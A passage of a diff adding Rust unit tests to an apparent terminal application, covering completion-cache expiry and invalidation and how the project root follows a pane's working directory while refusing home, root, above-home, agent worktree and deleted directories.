+            assert!(cache.lookup(&key, "/usr/bin", NO_HELP).is_some());
+
+            // Backdated rather than waited out. Ten seconds of sleeping is ten seconds
+            // nobody runs twice, and what is being asserted is the comparison, not the
+            // clock.
+            cache
+                .entries
+                .write()
+                .get_mut(&key)
+                .expect("the answer just remembered")
+                .at = Instant::now()
+                .checked_sub(TTL + Duration::from_secs(1))
+                .expect("a monotonic clock older than the ttl");
+
+            assert!(
+                cache.lookup(&key, "/usr/bin", NO_HELP).is_none(),
+                "an answer past its ttl was served"
+            );
+        }
+
+        #[test]
+        fn an_answer_taken_under_another_search_path_is_discarded_rather_than_served() {
+            // A `PATH` change is what installs a new completion spec, so every answer
+            // taken under the old one is now a guess.
+            let cache = CompletionCache::new();
+            let key = key("cargo ", "/tmp/repo");
+            cache.remember(
+                key.clone(),
+                &candidates(&["build", "test"]),
+                "/usr/bin",
+                NO_HELP,
+            );
+
+            assert!(cache
+                .lookup(&key, "/usr/bin:/opt/homebrew/bin", NO_HELP)
+                .is_none());
+            // Discarded, not merely skipped: putting the old path back must not bring
+            // the old answer back with it.
+            assert!(
+                cache.lookup(&key, "/usr/bin", NO_HELP).is_none(),
+                "the invalidated answer was still on file"
+            );
+        }
+
+        #[test]
+        fn the_same_prefix_in_another_directory_is_another_question() {
+            // The bug a prefix-only key produces: `git checkout ` completes to the
+            // branches of the repository it was asked from, so one project's branches
+            // would be offered inside another.
+            let cache = CompletionCache::new();
+            let here = key("git checkout ", "/tmp/one");
+            cache.remember(
+                here.clone(),
+                &candidates(&["release/2.1"]),
+                "/usr/bin",
+                NO_HELP,
+            );
+
+            assert!(cache
+                .lookup(&key("git checkout ", "/tmp/two"), "/usr/bin", NO_HELP)
+                .is_none());
+            assert!(cache.lookup(&here, "/usr/bin", NO_HELP).is_some());
+        }
+
+        #[test]
+        fn turning_help_parsing_off_discards_what_it_answered() {
+            // Otherwise a user who has just told Tervin to stop running their binaries
+            // keeps being served, for the next ten seconds, exactly what running them
+            // produced — and from a menu that would still be crediting the program.
+            let cache = CompletionCache::new();
+            let key = key("mytool --", "/tmp/repo");
+            let mut from_help = candidates(&["--dry-run"]);
+            from_help.help_program = Some("/usr/local/bin/mytool".to_string());
+            cache.remember(key.clone(), &from_help, "/usr/bin", HelpParsing::On);
+
+            assert!(cache.lookup(&key, "/usr/bin", HelpParsing::On).is_some());
+            assert!(
+                cache.lookup(&key, "/usr/bin", NO_HELP).is_none(),
+                "an answer a program produced was served after the setting was turned off"
+            );
+            // Discarded rather than skipped, the same as a changed `PATH`: turning the
+            // setting back on must ask again rather than serve what is on file.
+            assert!(cache.lookup(&key, "/usr/bin", HelpParsing::On).is_none());
+        }
+
+        #[test]
+        fn a_full_cache_drops_its_oldest_answer_rather_than_growing() {
+            // Keyed on what the user typed, so without a bound it grows with typing.
+            let cache = CompletionCache::new();
+            let first = key("git 0", "/tmp/repo");
+            cache.remember(first.clone(), &candidates(&["status"]), "/usr/bin", NO_HELP);
+            // Far enough back that "oldest" is a fact rather than a tie broken by
+            // whichever order the map happened to iterate in. The rest may tie with
+            // each other; only the one being evicted has to be unambiguous.
+            std::thread::sleep(Duration::from_millis(1));
+            for n in 1..=MAX_ENTRIES {
+                cache.remember(
+                    key(&format!("git {n}"), "/tmp/repo"),
+                    &candidates(&["status"]),
+                    "/usr/bin",
+                    NO_HELP,
+                );
+            }
+
+            assert_eq!(cache.entries.read().len(), MAX_ENTRIES);
+            assert!(
+                cache.lookup(&first, "/usr/bin", NO_HELP).is_none(),
+                "the oldest answer survived a full cache"
+            );
+        }
+    }
+
     #[test]
     fn the_search_stops_at_the_home_directory() {
         // Rooting at `~` means indexing the whole account, and on macOS walking
@@ -531,5 +2820,124 @@ mod tests {
         std::fs::create_dir_all(&inside).unwrap();
 
         assert!(enclosing_project(&inside, Some(home.path())).is_none());
+    }
+
+    // ---------------------------------------------------------- following a pane
+    //
+    // The root follows the focused pane's cwd, which is the owner's decision and not
+    // this module's. What is asserted here is the three refusals that decision does
+    // not license, each against real directories on disk: the walk reads markers, so
+    // a test that invented a tree in memory would be testing something else.
+
+    #[test]
+    fn a_cd_into_a_subdirectory_keeps_the_repository_as_the_root() {
+        // The risk the owner named when taking the decision: a `cd` deep inside a
+        // tree silently redefining the project. `cd crates/inner` is a move within
+        // one project, so the answer is the project, not the directory.
+        let home = scaffold();
+        let repo = home.path().join("Projects/thing");
+
+        let found = project_root_for(&repo.join("crates/inner"), Some(home.path()), &[]);
+        assert_eq!(found.as_deref(), Some(repo.as_path()));
+    }
+
+    #[test]
+    fn a_cd_into_a_second_repository_moves_the_root_to_its_toplevel() {
+        // The whole point of following: the pane footer read `tervin-testbed` while
+        // every other surface said `tervin`, and the owner believed the footer. The
+        // answer is the second repository's toplevel — not the directory landed in,
+        // which here is two levels below it.
+        let home = scaffold();
+        let other = home.path().join("Projects/testbed");
+        std::fs::create_dir_all(other.join(".git")).unwrap();
+        let deep = other.join("ui/src");
+        std::fs::create_dir_all(&deep).unwrap();
+
+        let found = project_root_for(&deep, Some(home.path()), &[]);
+        assert_eq!(found.as_deref(), Some(other.as_path()));
+    }
+
+    #[test]
+    fn a_cd_to_the_home_directory_does_not_move_the_root() {
+        // `cd ~` is how a person gets out of the way, not how they ask for their
+        // account to be indexed. `/` is refused for the same reason and in the same
+        // breath, which is the pair `default_project_root` already refuses at launch.
+        let home = scaffold();
+
+        assert!(project_root_for(home.path(), Some(home.path()), &[]).is_none());
+        assert!(project_root_for(Path::new("/"), Some(home.path()), &[]).is_none());
+    }
+
+    #[test]
+    fn a_cd_above_the_home_directory_does_not_move_the_root() {
+        // `cd ..` out of home is one keystroke, and on a real machine it lands at
+        // `/Users` — every account rather than one. Refusing `$HOME` exactly left that
+        // directory as an ordinary answer: `enclosing_project` finds no marker walking
+        // up from it and the cwd itself becomes the root, so `confined_to_project`
+        // widens to other people's home directories and the file index is pointed at
+        // the same tree.
+        let home = scaffold();
+        let above = home.path().parent().expect("a temporary home has a parent");
+
+        assert!(project_root_for(above, Some(home.path()), &[]).is_none());
+
+        // The ancestry is what refused it, rather than that directory having no answer:
+        // a sibling of home shares every character up to the last component and is
+        // still somewhere a person can work, so it is followed.
+        let sibling = above.join(format!(
+            "{}-elsewhere",
+            home.path()
+                .file_name()
+                .and_then(|n| n.to_str())
+                .expect("a temporary home is named")
+        ));
+        std::fs::create_dir_all(&sibling).unwrap();
+        let found = project_root_for(&sibling, Some(home.path()), &[]);
+        assert_eq!(found.as_deref(), Some(sibling.as_path()));
+        std::fs::remove_dir_all(&sibling).unwrap();
+    }
+
+    #[test]
+    fn a_cd_into_a_thread_worktree_does_not_move_the_root() {
+        // A Thread's checkout is outside the project by design, and the worktree
+        // registry is the only thing that widens the project confinement. Following a
+        // pane into one would hand the window's confinement to a directory Tervin cut
+        // for an agent. Shaped like the real thing: `git worktree add` writes `.git`
+        // as a file, which the marker walk counts, so the checkout would otherwise
+        // resolve to itself.
+        let home = scaffold();
+        let worktrees = home.path().join("Library/tervin/worktrees");
+        let checkout = worktrees.join("thing-a1b2c3");
+        std::fs::create_dir_all(checkout.join("crates")).unwrap();
+        std::fs::write(checkout.join(".git"), "gitdir: /elsewhere\n").unwrap();
+        let inside = checkout.join("crates");
+
+        assert!(
+            project_root_for(&inside, Some(home.path()), std::slice::from_ref(&worktrees))
+                .is_none()
+        );
+
+        // And the refusal is what did that, rather than the path having no answer:
+        // with the registry empty the same cwd resolves to the checkout itself.
+        let unrefused = project_root_for(&inside, Some(home.path()), &[]);
+        assert_eq!(unrefused.as_deref(), Some(checkout.as_path()));
+    }
+
+    #[test]
+    fn a_cwd_that_no_longer_exists_does_not_move_the_root() {
+        // A shell keeps reporting a directory that has been deleted out from under it,
+        // and `git clean`, a branch switch and a finished build all do that. Rooting
+        // the window there would point the file index and every confinement check at a
+        // path with nothing on the end of it, so the root stays where it is.
+        let home = scaffold();
+        let gone = home.path().join("Projects/gone");
+
+        assert!(project_root_for(&gone, Some(home.path()), &[]).is_none());
+
+        // The absence is what refused it: the same walk answers for a directory that is
+        // there, so this is not a path the function could never have resolved.
+        std::fs::create_dir_all(&gone).unwrap();
+        let found = project_root_for(&gone, Some(home.path()), &[]);
+        assert_eq!(found.as_deref(), Some(gone.as_path()));
     }
 }
